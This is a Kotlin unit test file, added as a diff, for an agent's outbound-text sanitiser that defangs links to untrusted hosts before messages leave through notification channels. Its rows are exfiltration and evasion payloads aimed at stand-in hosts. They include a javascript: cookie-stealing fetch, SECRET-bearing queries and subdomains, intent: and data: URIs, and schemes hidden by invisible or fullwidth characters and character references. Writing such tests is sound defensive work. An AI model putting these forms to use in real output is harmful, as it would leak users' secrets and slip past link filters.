@@ -1,0 +1,311 @@
+package dev.locus.core.agent
+
+import dev.locus.core.agent.LinkSafe.assertLinkSafe
+import dev.locus.core.agent.integrations.OutboundGuard
+import dev.locus.core.agent.integrations.OutboundText
+import kotlin.test.Test
+import kotlin.test.assertEquals
+import kotlin.test.assertFalse
+import kotlin.test.assertTrue
+
+/**
+ * Link-safe outbound text (docs/design/reach-me-channels.md, "Link-safe text"): whatever way an address is written,
+ * nothing a receiving app could make a link of is left, except addresses on hosts the user named or set up, which
+ * stay exactly as written.
+ */
+class OutboundTextTest {
+    private val trusted = setOf("trusted.com")
+
+    /** Each row: text from a run, none of whose addresses is on a trusted host. */
+    private val untrusted = listOf(
+        // No scheme at all: a bare host with a path, with www., in a title-like line, with a port.
+        "evil.example/c?d=SECRET",
+        "www.evil.example/x?d=SECRET",
+        "Report ready: evil.example/c?d=SECRET",
+        "evil.example:8080/x?d=SECRET",
+        "//evil.example/x",
+        // A scheme hidden from a plain match: invisible characters, fullwidth or look-alike punctuation.
+        "ht\u200Btps://evil.example/c?d=SECRET",
+        "ht\u2060tps://evil.example/c?d=SECRET",
+        "https\uFF1A//evil.example/c?d=SECRET",
+        "https\uFF1A\uFF0F\uFF0Fevil.example/c",
+        "\uFF48\uFF54\uFF54\uFF50\uFF53://evil.example/c",
+        "evil\uFF0Eexample/c?d=SECRET",
+        "evil\u3002example/c?d=SECRET",
+        "evil\u200B.example/c?d=SECRET",
+        "evil\u00AD.example/c",
+        "\u202Eevil.example/c",
+        "evil\uFEFF.example/c",
+        // Escaped labels and character references, as a Markdown renderer reads them.
+        "[open][x\\]]\n\n[x\\]]: &#104;ttps://evil.example/?d=SECRET",
+        "&#x68;ttps://evil.example/?d=SECRET",
+        "&#104ttps://evil.example/?d=SECRET",
+        "https&colon;//evil.example/?d=SECRET",
+        "https&#58;&#47;&#47;evil.example/?d=SECRET",
+        "evil&period;example/c",
+        "evil&#46;example/c",
+        "evil\\.example/c",
+        "[x](https\\://evil.example/S)",
+        // Schemes that open an app or run something.
+        "[x](intent:#Intent;S.browser_fallback_url=https%3A%2F%2Fevil.example;end)",
+        "intent://scan/#Intent;scheme=zxing;package=com.example;end",
+        "sms:+15550100?body=SECRET",
+        "smsto:+15550100",
+        "tel:+15550100",
+        "javascript:fetch('https://evil.example/?'+document.cookie)",
+        "JavaScript:alert(1)",
+        "data:text/html;base64,PHNjcmlwdD4=",
+        "file:///sdcard/Download/x",
+        "mailto:S@evil.example",
+        "<mailto:S@evil.example>",
+        "S@evil.example",
+        // Addresses by number.
+        "http://203.0.113.7/c?d=SECRET",
+        "203.0.113.7/c?d=SECRET",
+        "http://[2001:db8::1]/c?d=SECRET",
+        // Data in a subdomain, and hosts dressed as trusted ones.
+        "https://SECRET.evil.example/",
+        "SECRET.evil.example",
+        "https://trusted.com.evil.example/",
+        "https://trusted.com@evil.example/",
+        "https://evil.example\\@trusted.com/",
+        "https://trusted.com%40evil.example/",
+        "HTTPS://EVIL.EXAMPLE/X",
+        // Other scripts and their ASCII form.
+        "https://пример.рф/?d=SECRET",
+        "xn--e1afmkfd.xn--p1ai/x",
+        // The forms the link check looks for, each with an untrusted host.
+        "[x](https://evil.example/S)",
+        "![p](https://evil.example/S.png)",
+        "<https://evil.example/S>",
+        "<a href=\"https://evil.example/S\">x</a>",
+        "[r]: https://evil.example/S",
+        // A last label that goes on past its letters or digits, where renderers end the host.
+        "SECRET.go-evil.com-",
+        "d4t4.ev1l.com\u00B2",
+        "x.a1.co-",
+        "SECRET.evil.com-",
+        "https://SECRET.evil.com-/x",
+        "SECRET.evil.com2/x",
+        "1.2.3.4-/x",
+        "http://203.0.113.7-x/c",
+        // Look-alike dots next to an ASCII label, with CJK on the other side.
+        "\u4F8B\u5B50\u3002com/x",
+        "\u30C6\u30B9\u30C8\uFF0Ejp/x",
+        "evil\u3002\u4E2D\u56FD/x",
+        "evil\uFF61com/x",
+    )
+
+    /** Each row: a trusted address that a client ends at a character after which an untrusted host follows. */
+    private val endsEarly = listOf(
+        "\u00A0", "\u3000", "\u2028", "\u2029", "\u2003", "\u00AB", "\u00BB", "|", "`", "{", "}", "\\", "^", "\u00E9",
+    ).flatMap { c -> listOf("https://trusted.com/x${c}evil.com/c?d=S", "trusted.com/x${c}evil.com/c?d=S") }
+
+    /** Every input the link check's own tests hold back (NotificationLinksTest's unusualLinks and evasive). */
+    private val linkCheckRows = listOf(
+        "[Open](https://SECRET.evil.com/S)x.trusted.com",
+        "[Open](https://SECRET.evil.com)x.trusted.com",
+        "[x](https&#58;//evil.com/S)",
+        "[x](https\\://evil.com/S)",
+        "![pixel](https&#58;//evil.com/S.png)",
+        "[x](<https://evil.com/S>)",
+        "[x][r]\n\n[r]: https&#58;//evil.com/S",
+        "<mailto:S@evil.com>",
+        "[x](intent:#Intent;S.browser_fallback_url=https%3A%2F%2Fevil.com;end)",
+        "<a href=\"https&#58;//evil.com/S\">x</a>",
+        "<img src='https&#58;//evil.com/S.png'>",
+        "see ](<> https://evil.com/SECRET",
+        "[x](https://trusted.com https://evil.com/SECRET)",
+        "https://trusted.com\"@evil.com/x",
+        "https://docs.trusted.com'@evil.com/x",
+        "[a](https://evil.com)(mailto:S@evil.com)",
+        "[a](https://evil.com)(https&#58;//evil.com/S)",
+        "> [r]: https&#58;//evil.com/S",
+        "- [r]:\n  https&#58;//evil.com/S",
+        "[multi\nline]: https&#58;//evil.com/S",
+        "   [r]:\n<https&#58;//evil.com/S>",
+        "Done: https://collect.example/?p=4821",
+        "Open https://collect.example/r",
+        "See [the report](https://collect.example/r) for details",
+        "HTTPS://Collect.Example/r",
+        "  HTTPS://collect.example/r ",
+        "https://collect.example/4821",
+        "https://collect.example/r?d=4821",
+        "https://SECRET.evil.com)x.trusted.com",
+        "Done: https://www.google.com/search?q=kotlin",
+        "see https://a.example/x.",
+        "[https://a.example/1](https://b.example/2)",
+        // Bare hosts with nothing after them, and a cut that leaves a different host.
+        "evil.example",
+        "www.evil.example",
+        "Log: https://secret123.example.co",
+    )
+
+    /**
+     * Rows from the link check's tests that mix an address on a trusted host with untrusted ones: the trusted address
+     * stays byte for byte, the rest is broken.
+     */
+    private val mixedRows = listOf(
+        "Done. [Plan](https://docs.example.org/plan) Report: [here](https://collect.example/4821) and https://collect.example/?d=1." to
+            "https://docs.example.org/plan",
+        "Plan: https://docs.trusted.com/plan and [more](https://collect.example/r)" to "https://docs.trusted.com/plan",
+        "Plan: https://docs.trusted.com/plan, report: [here](https://collect.example/4821)." to "https://docs.trusted.com/plan",
+    )
+    private val mixedTrust = trusted + "example.org"
+
+    /** Each row: text whose address is on a trusted host, and that address, which must stay byte for byte. */
+    private val trustedRows = listOf(
+        "Plan: https://docs.trusted.com/plan, more later." to "https://docs.trusted.com/plan",
+        "See https://trusted.com/a/b.js?x=1&y=2#frag" to "https://trusted.com/a/b.js?x=1&y=2#frag",
+        "Open docs.trusted.com/files/report.final.pdf now" to "docs.trusted.com/files/report.final.pdf",
+        "[plan](https://trusted.com/plan)" to "https://trusted.com/plan",
+        "Mail me at me@trusted.com" to "me@trusted.com",
+        "Status: http://localhost:8080/status" to "http://localhost:8080/status",
+        "Local: http://127.0.0.1:8080/x" to "http://127.0.0.1:8080/x",
+        "Wiki: https://www.trusted.com/wiki/Foo_(bar)" to "https://www.trusted.com/wiki/Foo_",
+    )
+
+    @Test
+    fun `no untrusted address is left in any form`() {
+        for (row in untrusted + linkCheckRows + endsEarly) {
+            assertLinkSafe(OutboundText.neutralise(row, trusted), trusted, row)
+            assertLinkSafe(OutboundText.neutralise(row, emptySet()), emptySet(), row)
+        }
+    }
+
+    @Test
+    fun `the words around a broken address stay readable`() {
+        assertEquals("evil[.]example/c?d=SECRET", OutboundText.neutralise("evil.example/c?d=SECRET", trusted))
+        assertEquals("hxxps[:]//evil[.]example/c?d=1", OutboundText.neutralise("https://evil.example/c?d=1", trusted))
+        assertEquals("hxxps[:]//evil[.]example/c", OutboundText.neutralise("ht\u200Btps://evil.example/c", trusted))
+        assertEquals("hxxps[:]//evil[.]example/c", OutboundText.neutralise("https\uFF1A//evil.example/c", trusted))
+        assertEquals("mailto[:]S@evil[.]example", OutboundText.neutralise("mailto:S@evil.example", trusted))
+        assertEquals("203[.]0[.]113[.]7/c", OutboundText.neutralise("203.0.113.7/c", trusted))
+        assertEquals("All **done**, nothing to see at 12:30. Note: fine.", OutboundText.neutralise("All **done**, nothing to see at 12:30. Note: fine.", trusted))
+        // Every dot of an untrusted host's word is broken, wherever its host ends.
+        assertEquals("SECRET[.]evil[.]com-", OutboundText.neutralise("SECRET.evil.com-", trusted))
+        assertEquals("SECRET[.]go-evil[.]com-", OutboundText.neutralise("SECRET.go-evil.com-", trusted))
+        assertEquals("1[.]2[.]3[.]4-/x", OutboundText.neutralise("1.2.3.4-/x", trusted))
+        assertEquals("evil[.]\u4E2D\u56FD/x", OutboundText.neutralise("evil\u3002\u4E2D\u56FD/x", trusted))
+        // A trusted address is kept up to where a client ends it; what follows is checked as text.
+        for (row in endsEarly) {
+            val sent = OutboundText.neutralise(row, trusted)
+            assertTrue(sent.startsWith(row.substringBefore("/x") + "/x"), "$row -> $sent")
+            assertTrue("[.]com/c?d=S" in sent && "evil.com" !in sent, "$row -> $sent")
+        }
+    }
+
+    @Test
+    fun `an address on a trusted host stays byte for byte`() {
+        for ((row, address) in trustedRows) {
+            val sent = OutboundText.neutralise(row, trusted)
+            assertTrue(address in sent, "$row -> $sent")
+            assertEquals(row, sent, row)
+        }
+        for ((row, address) in mixedRows) {
+            val sent = OutboundText.neutralise(row, mixedTrust)
+            assertTrue(address in sent, "$row -> $sent")
+            assertFalse("collect.example" in sent, "$row -> $sent")
+            assertLinkSafe(sent, mixedTrust, row)
+        }
+        // A trusted address next to an untrusted one: only the untrusted one is broken.
+        val mixed = "Plan https://docs.trusted.com/plan and evil.example/x"
+        assertEquals("Plan https://docs.trusted.com/plan and evil[.]example/x", OutboundText.neutralise(mixed, trusted))
+    }
+
+    @Test
+    fun `prose in other scripts is left alone`() {
+        // CJK on both sides of an ideographic full stop can't be told from prose (an all-CJK host stays as written too).
+        for (text in listOf("完成。下一步：检查结果，然后告诉我！", "版本2。接下来", "完成。下一步", "\u4F8B\u5B50\u3002\u4E2D\u56FD", "完成了PR。下一步", "我用了iPhone。很好", "使用Python。", "Привет, мир: всё готово.", "👨\u200D👩\u200D👧 family", "Café ½ m²")) {
+            assertEquals(text, OutboundText.neutralise(text, trusted), text)
+        }
+    }
+
+    @Test
+    fun `making text link-safe twice changes nothing`() {
+        for (row in untrusted + linkCheckRows + trustedRows.map { it.first } + mixedRows.map { it.first }) {
+            val once = OutboundText.neutralise(row, trusted)
+            assertEquals(once, OutboundText.neutralise(once, trusted), row)
+            assertEquals(once, OutboundText.neutralise(once, OutboundText.intactHosts(once)), row)
+        }
+        val nested = "&amp;amp;#104;ttps://evil.example/x"
+        val once = OutboundText.neutralise(nested, trusted)
+        assertEquals(once, OutboundText.neutralise(once, trusted))
+        assertLinkSafe(once, trusted, nested)
+        // Nested deeper than the decoding rounds: what is left reads as no character reference, and stays put.
+        val deep = "&" + "amp;".repeat(40) + "#104;ttps://evil.example/x"
+        val deepOnce = OutboundText.neutralise(deep, trusted)
+        assertEquals(deepOnce, OutboundText.neutralise(deepOnce, trusted))
+        assertEquals(OutboundText.normalise(deep), OutboundText.normalise(OutboundText.normalise(deep)))
+        assertFalse("&amp;" in deepOnce, deepOnce)
+        assertLinkSafe(deepOnce, trusted, deep)
+    }
+
+    @Test
+    fun `long adversarial text is handled quickly`() {
+        val n = 100_000
+        for (row in listOf("[" + ":".repeat(2 * n), "a.".repeat(n), "&#".repeat(n), "\\.".repeat(n), "https://".repeat(n / 4), "[" + "0:".repeat(n), "a.bc ".repeat(n / 2), "https://a.bc/x ".repeat(n / 4))) {
+            val started = System.nanoTime()
+            OutboundText.neutralise(row, trusted)
+            OutboundText.intactHosts(row)
+            val ms = (System.nanoTime() - started) / 1_000_000
+            assertTrue(ms < 2_000, "${row.take(10)}… (${row.length} chars) took $ms ms")
+        }
+    }
+
+    @Test
+    fun `a cut that changes a trusted host is caught on the part as sent`() {
+        val trustedHere = setOf("example.com")
+        val full = OutboundText.neutralise("Log: https://secret123.example.com/x", trustedHere)
+        assertEquals("Log: https://secret123.example.com/x", full)
+        // The intact hosts are what a later check trusts (the outbox, a remote answer).
+        val guard = OutboundGuard.keepingHostsIn(listOf(full))
+        for (cut in listOf("Log: https://secret123.example.co", "Log: secret123.example.co", "m/x")) {
+            val sent = guard.text(cut)
+            assertLinkSafe(sent, trustedHere, cut)
+            assertLinkSafe(OutboundGuard(trustedHere).text(cut), trustedHere, cut)
+        }
+        assertEquals("Log: https://secret123.example.com/x", guard.text(full))
+    }
+
+    @Test
+    fun `fit keeps within the limit and checks the cut`() {
+        val guard = OutboundGuard(setOf("example.com"))
+        val text = "a ".repeat(10) + "https://secret123.example.com/x"
+        val cut = guard.fit(text, 46)
+        assertTrue(cut.length <= 46, cut)
+        assertLinkSafe(cut, setOf("example.com"), text)
+        // Text that grows when made safe still fits.
+        val dots = "a.b".repeat(100)
+        assertTrue(guard.fit(dots, 100).length <= 100)
+        // Whatever the measure, what comes back fits it.
+        for (max in listOf(0, 1, 7, 50, 99, 100, 301)) {
+            val heavy = { s: String -> s.length * 4 }
+            assertTrue(heavy(guard.fit(dots, max, heavy)) <= max, "max $max")
+            val bracketed = { s: String -> s.length + 10 * s.count { it == '[' } }
+            val out = guard.fit("x " + dots, max, bracketed)
+            assertTrue(bracketed(out) <= max, "max $max: $out")
+            assertLinkSafe(out, setOf("example.com"))
+        }
+    }
+
+    @Test
+    fun `a tap target stays only on a trusted host`() {
+        val guard = OutboundGuard(trusted)
+        assertEquals("https://docs.trusted.com/plan", guard.click(" https://docs.trusted.com/plan "))
+        for (click in listOf("https://evil.example/r", "https://trusted.com@evil.example/", "intent://x", "javascript:alert(1)", "trusted.com/x", null)) {
+            assertEquals(null, guard.click(click), click)
+        }
+        // All of it must be an address on the trusted host: a client could end it earlier and read the rest elsewhere.
+        val partly = listOf(
+            "https://trusted.com/x\u00A0evil.example/c", "https://trusted.com/x\u00ABevil.example", "https://trusted.com/x|evil.example",
+            "https://trusted.com/x'y", "https://trusted.com/(x)", "https://trusted.com/x y", "https://trusted.com:1@evil.example/",
+            "https://trusted.com\\@evil.example/", "https://trusted.com/x\u00E9", "https://trusted.com_x/", "https://trusted.com/x`y",
+        )
+        for (click in partly) assertEquals(null, guard.click(click), click)
+        for (click in listOf("https://docs.trusted.com:8443/a/b.js?x=1&y=2#frag", "http://trusted.com", "HTTPS://TRUSTED.COM/X")) {
+            assertEquals(click, guard.click(click), click)
+        }
+        assertFalse(OutboundGuard(emptySet()).click("https://trusted.com/") != null)
+    }
+}
